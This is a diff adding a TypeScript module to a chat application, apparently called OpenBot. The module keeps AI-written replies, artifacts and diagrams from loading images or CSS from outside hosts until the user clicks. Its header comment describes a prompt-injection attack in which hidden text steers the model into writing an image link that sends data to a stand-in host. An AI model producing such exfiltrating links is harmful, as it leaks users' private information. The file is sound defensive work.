@@ -1,0 +1,408 @@
+import { hostOfAddress, isOwnAddressOf } from "@openbot/shared/web-address";
+import { embedConfig } from "@/lib/embed/config";
+
+/**
+ * NOTHING A BOT WROTE LOADS FROM ANOTHER HOST UNTIL THE PERSON CLICKS.
+ *
+ * A Bot's words, its artifacts and the interfaces it draws are the model's output, and the model
+ * reads whatever it was shown: a web page, an email, a file. Steered by words hidden in one of them,
+ * it can write a picture whose address carries what it knows (`![](https://someone.example/x?d=…)`),
+ * and a browser that draws the picture sends it there with no click. So, as Claude does (Rehberger,
+ * 1 Aug 2023: a "Show Image" button, and nothing loads until it is pressed), a picture from another
+ * host is drawn as a placeholder with a Show image button (components/web-image.tsx), and everything
+ * else that would load from another host by itself is taken out: a `srcset`, a video's poster and
+ * source, a track, an SVG `<image>`, `<use>` or `<feImage>`, a `background` attribute, and every
+ * CSS `url()`, `image-set()` and `@import`, in a `style` attribute and in a `<style>`.
+ *
+ * OURS LOADS AT ONCE. This OpenBot's own address (the page's, and the server's when OpenBot is
+ * embedded), a relative address, `data:` and `blob:` never leave this OpenBot, so a generated
+ * picture, an attachment and an artifact's stored pictures draw as before.
+ *
+ * One rule for every surface: the reply's renderer (`rehypeHoldWebResources`, after the sanitizer
+ * in `BotMarkdown`), an artifact's HTML and SVG (artifacts/kinds/sanitize.ts), a slide's picture and
+ * the interface components a Bot draws (lib/copilot/a2ui-media.tsx) all ask `isOwnAddress`, which
+ * reads shared/web-address.ts, the same rule OpenBot Mobile's replies keep (mobile/src/held-images.ts).
+ */
+
+const FALLBACK_BASE = "http://openbot.invalid/";
+
+/** Where a relative address points: the page, or a stand-in outside a browser. */
+function pageBase(): string {
+  return typeof window === "undefined" ? FALLBACK_BASE : window.location.href;
+}
+
+/** The origins that are this OpenBot: the page's, and the server's when OpenBot is embedded. */
+export function ownOrigins(): string[] {
+  const origins = [new URL(pageBase()).origin];
+  try {
+    const api = embedConfig()?.apiBaseUrl;
+    if (api) origins.push(new URL(api).origin);
+  } catch {
+    // A broken embed configuration names no server; the page's own origin still counts.
+  }
+  return origins;
+}
+
+/**
+ * Whether loading `address` stays inside this OpenBot: a relative address, one on this OpenBot's
+ * own origin, `data:`, `blob:` or `about:`. Anything else, a web address on another host, a
+ * protocol-relative `//host/…`, a scheme the browser would hand elsewhere or an address that doesn't
+ * parse, is not.
+ */
+export function isOwnAddress(
+  address: string,
+  origins: readonly string[] = ownOrigins(),
+  base: string = pageBase(),
+): boolean {
+  return isOwnAddressOf(address, origins, base);
+}
+
+/** A web address on another host, as it would load: the one kind a click can show. */
+export function isWebAddress(address: string): boolean {
+  if (isOwnAddress(address)) return false;
+  try {
+    const url = new URL(address.trim(), pageBase());
+    return url.protocol === "https:" || url.protocol === "http:";
+  } catch {
+    return false;
+  }
+}
+
+/** The host a web address is on, for the placeholder to name, or nothing. */
+export function hostOf(address: string): string | undefined {
+  return hostOfAddress(address, pageBase());
+}
+
+/**
+ * A `srcset` with only the candidates that stay inside this OpenBot, or nothing when none do. Each
+ * candidate is an address and an optional width or density, separated by commas.
+ */
+export function ownSrcset(
+  srcset: string,
+  own: (address: string) => boolean = (address) => isOwnAddress(address),
+): string | undefined {
+  const kept: string[] = [];
+  for (const { address, descriptors } of srcsetCandidates(srcset))
+    if (own(address))
+      kept.push(descriptors ? `${address} ${descriptors}` : address);
+  return kept.length > 0 ? kept.join(", ") : undefined;
+}
+
+/**
+ * A `srcset`'s candidates, read as the HTML standard reads them: an address runs to the next space
+ * (a comma inside it, as in a `data:` address, is part of it; commas at its end close it), and its
+ * descriptors run to the next comma.
+ */
+function srcsetCandidates(
+  srcset: string,
+): { address: string; descriptors: string }[] {
+  const candidates: { address: string; descriptors: string }[] = [];
+  let at = 0;
+  const space = /[\t\n\f\r ]/;
+  while (at < srcset.length) {
+    while (
+      at < srcset.length &&
+      (space.test(srcset[at] ?? "") || srcset[at] === ",")
+    )
+      at += 1;
+    if (at >= srcset.length) break;
+    let end = at;
+    while (end < srcset.length && !space.test(srcset[end] ?? "")) end += 1;
+    let address = srcset.slice(at, end);
+    at = end;
+    let descriptors = "";
+    if (/,+$/.test(address)) {
+      address = address.replace(/,+$/, "");
+    } else {
+      let depth = 0;
+      let stop = at;
+      while (stop < srcset.length) {
+        const char = srcset[stop];
+        if (char === "(") depth += 1;
+        else if (char === ")") depth = Math.max(0, depth - 1);
+        else if (char === "," && depth === 0) break;
+        stop += 1;
+      }
+      descriptors = srcset.slice(at, stop).trim();
+      at = stop + 1;
+    }
+    if (address) candidates.push({ address, descriptors });
+  }
+  return candidates;
+}
+
+/** A CSS escape: up to six hex digits and one space after them, or any other one character. */
+const CSS_ESCAPE = /\\(?:([0-9a-f]{1,6})[ \t\n\r\f]?|([^\n\r\f0-9a-f]))/gi;
+
+/**
+ * CSS with its escapes written out, so `\75 rl(` is read as the `url(` the browser reads.
+ */
+function unescapeCss(css: string): string {
+  if (!css.includes("\\")) return css;
+  return css.replace(CSS_ESCAPE, (_, hex: string | undefined, other) => {
+    if (hex === undefined) return other as string;
+    const code = Number.parseInt(hex, 16);
+    return code === 0 || code > 0x10ffff || (code >= 0xd800 && code <= 0xdfff)
+      ? "�"
+      : String.fromCodePoint(code);
+  });
+}
+
+/** Functions that name a picture to load by a string inside them. */
+const IMAGE_FUNCTIONS = new Set([
+  "image-set",
+  "-webkit-image-set",
+  "image",
+  "cross-fade",
+  "-webkit-cross-fade",
+  "src",
+]);
+
+/** The index just past the `)` that closes the function whose `(` is at `open`, or -1. */
+function closing(css: string, open: number): number {
+  let depth = 0;
+  let quote: string | null = null;
+  for (let index = open; index < css.length; index += 1) {
+    const char = css[index];
+    if (quote) {
+      if (char === "\\") index += 1;
+      else if (char === quote) quote = null;
+      continue;
+    }
+    if (char === '"' || char === "'") quote = char;
+    else if (char === "(") depth += 1;
+    else if (char === ")") {
+      depth -= 1;
+      if (depth === 0) return index + 1;
+    }
+  }
+  return -1;
+}
+
+/** The address a `url(…)` names, its quotes and spaces taken off. */
+function urlTarget(inside: string): string {
+  const trimmed = inside.trim();
+  const quoted = /^(['"])([\s\S]*)\1$/.exec(trimmed);
+  return (quoted ? quoted[2] : trimmed) ?? "";
+}
+
+/**
+ * CSS with nothing in it that loads from another host: `@import` is taken out, and a `url()` or an
+ * `image-set()` (and the other functions that name a picture) that names another host becomes
+ * `none`. A reference inside the same document (`url(#gradient)`) and an address of this OpenBot's
+ * own stay. Read with its escapes written out, as the browser reads it.
+ */
+export function cssWithoutOutsideLoads(
+  input: string,
+  own: (address: string) => boolean = (address) => isOwnAddress(address),
+): string {
+  const css = unescapeCss(input).replace(/@import\b[^;]*;?/gi, "");
+  let out = "";
+  let at = 0;
+  const name = /(-?[a-z][a-z0-9-]*)\(/gi;
+  for (;;) {
+    name.lastIndex = at;
+    const match = name.exec(css);
+    if (!match) break;
+    const fn = (match[1] ?? "").toLowerCase();
+    const open = match.index + match[0].length - 1;
+    if (fn !== "url" && !IMAGE_FUNCTIONS.has(fn)) {
+      // Not one that loads: read on inside it, for a `url()` nested in a `var()` fallback and the like.
+      out += css.slice(at, open + 1);
+      at = open + 1;
+      continue;
+    }
+    const end = closing(css, open);
+    const whole =
+      end === -1 ? css.slice(match.index) : css.slice(match.index, end);
+    const inside = whole.slice(match[0].length, end === -1 ? undefined : -1);
+    let keep: boolean;
+    if (fn === "url") {
+      const target = urlTarget(inside);
+      keep = target.startsWith("#") || (target !== "" && own(target));
+    } else {
+      // Every string and every `url()` inside must be a reference or our own.
+      const strings = [
+        ...inside.matchAll(/(['"])((?:\\.|(?!\1)[\s\S])*)\1/g),
+      ].map((found) => found[2] ?? "");
+      keep =
+        cssWithoutOutsideLoads(inside, own) === inside &&
+        strings.every((value) => value.startsWith("#") || own(value));
+    }
+    out += css.slice(at, match.index) + (keep ? whole : "none");
+    at = end === -1 ? css.length : end;
+  }
+  return out + css.slice(at);
+}
+
+/** A transparent pixel: what an address held back in a diagram's source loads instead. */
+export const BLANK_PICTURE =
+  "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7";
+
+/** A web address or a protocol-relative one, as written in a diagram's source. */
+const ADDRESS_IN_TEXT = /(?:https?:)?\/\/[^\s"'()<>`|]+/gi;
+
+/**
+ * A Mermaid diagram's source with every address that would load from another host replaced by a
+ * blank picture, and how many there were. Before Mermaid draws, not after: Mermaid lays a diagram
+ * out in the live page, so a picture in it (an image shape, `A@{ img: "https://…" }`) or a style's
+ * `url()` would load while it measured, before any sanitising of what it returns. A `click` line's
+ * link is followed only on a click, and stays. `style`, `classDef` and `%%{init}%%` lines are read
+ * as CSS too, escapes and all.
+ */
+export function mermaidWithoutOutsideLoads(
+  source: string,
+  own: (address: string) => boolean = (address) => isOwnAddress(address),
+): { source: string; held: number } {
+  let held = 0;
+  const lines = source.split("\n").map((line) => {
+    if (/^\s*click\b/i.test(line)) return line;
+    let text = line;
+    if (/^\s*(?:style|classDef|linkStyle)\b|%%\{/i.test(text)) {
+      const clean = cssWithoutOutsideLoads(text, own);
+      if (clean !== text) held += 1;
+      text = clean;
+    }
+    return text.replace(ADDRESS_IN_TEXT, (address) => {
+      if (own(address)) return address;
+      held += 1;
+      return BLANK_PICTURE;
+    });
+  });
+  return { source: lines.join("\n"), held };
+}
+
+/** Whether CSS (or an SVG paint like `fill="url(…)"`) names anything that could load. */
+const MAY_LOAD_CSS =
+  /(?:url|image|image-set|cross-fade|src|@import)\s*\(|@import|\\/i;
+
+/** The part of an HTML tree (hast) the plugin reads and changes. */
+type HastNode = {
+  type: string;
+  tagName?: string;
+  value?: string;
+  properties?: Record<string, unknown>;
+  children?: HastNode[];
+};
+
+/** Elements that load or run something of their own, which the sanitizer already removes. */
+const NEVER_DRAWN = new Set([
+  "script",
+  "iframe",
+  "frame",
+  "frameset",
+  "object",
+  "embed",
+  "applet",
+  "link",
+  "meta",
+  "base",
+  "portal",
+]);
+
+/** Properties (hast's names) that load the address they hold, on any element. */
+const LOADS = [
+  "src",
+  "poster",
+  "background",
+  "data",
+  "lowsrc",
+  "dynsrc",
+  "codeBase",
+  "archive",
+  "manifest",
+  "icon",
+] as const;
+
+/** Properties that are text a person reads, never CSS. */
+const WORDS = new Set([
+  "alt",
+  "title",
+  "ariaLabel",
+  "value",
+  "label",
+  "dataWebImage",
+]);
+
+/** The attribute a held picture's address moves to, so nothing loads it until it is asked for. */
+export const HELD_IMAGE_ATTRIBUTE = "data-web-image";
+
+/**
+ * The element a held picture becomes in a Bot's Markdown, drawn by the `web-image` component as
+ * Show image. Not an `img`, so a picture of OpenBot's own is still Streamdown's (its download
+ * button, its "not available" line).
+ */
+export const HELD_IMAGE_TAG = "web-image";
+
+/**
+ * A rehype plugin: in a Bot's words, after the sanitizer, nothing loads from another host until the
+ * person asks. A picture from another host keeps its place as a `<web-image>` with its address in
+ * `data-web-image` (no `src`, so nothing fetches it), for the `web-image` component to draw as Show
+ * image. Every other address that would load by itself is taken off, CSS included. See the top of
+ * this file.
+ *
+ * NO OPTIONS. Streamdown keeps one processor per set of plugins, keyed by their options; this one
+ * reads this OpenBot's own origin from the page each time it runs.
+ */
+export function rehypeHoldWebResources() {
+  return (tree: HastNode) => {
+    const origins = ownOrigins();
+    const own = (address: string) => isOwnAddress(address, origins);
+    const visit = (node: HastNode) => {
+      if (node.children) {
+        node.children = node.children.filter(
+          (child) =>
+            !(child.type === "element" && NEVER_DRAWN.has(child.tagName ?? "")),
+        );
+      }
+      if (node.type === "element") {
+        const tag = node.tagName ?? "";
+        const properties = { ...(node.properties ?? {}) };
+        if (tag === "img" && typeof properties.src === "string") {
+          if (!own(properties.src)) {
+            node.tagName = HELD_IMAGE_TAG;
+            // hast's name for `data-web-image`.
+            properties.dataWebImage = properties.src;
+            delete properties.src;
+            delete properties.srcSet;
+          }
+        }
+        for (const key of LOADS) {
+          const value = properties[key];
+          if (typeof value === "string" && !own(value)) delete properties[key];
+        }
+        for (const key of ["srcSet", "imageSrcSet"]) {
+          const value = properties[key];
+          if (typeof value !== "string") continue;
+          const kept = ownSrcset(value, own);
+          if (kept === undefined) delete properties[key];
+          else properties[key] = kept;
+        }
+        // A link is followed on a click; any other `href` (SVG's `<image>`, `<use>`) loads.
+        if (tag !== "a" && tag !== "area") {
+          for (const key of ["href", "xLinkHref"]) {
+            const value = properties[key];
+            if (
+              typeof value === "string" &&
+              !value.trim().startsWith("#") &&
+              !own(value)
+            )
+              delete properties[key];
+          }
+        }
+        for (const [key, value] of Object.entries(properties)) {
+          if (WORDS.has(key) || typeof value !== "string") continue;
+          if (MAY_LOAD_CSS.test(value))
+            properties[key] = cssWithoutOutsideLoads(value, own);
+        }
+        node.properties = properties;
+        if (tag === "style")
+          for (const child of node.children ?? [])
+            if (child.type === "text" && typeof child.value === "string")
+              child.value = cssWithoutOutsideLoads(child.value, own);
+      }
+      for (const child of node.children ?? []) visit(child);
+    };
+    visit(tree);
+  };
+}
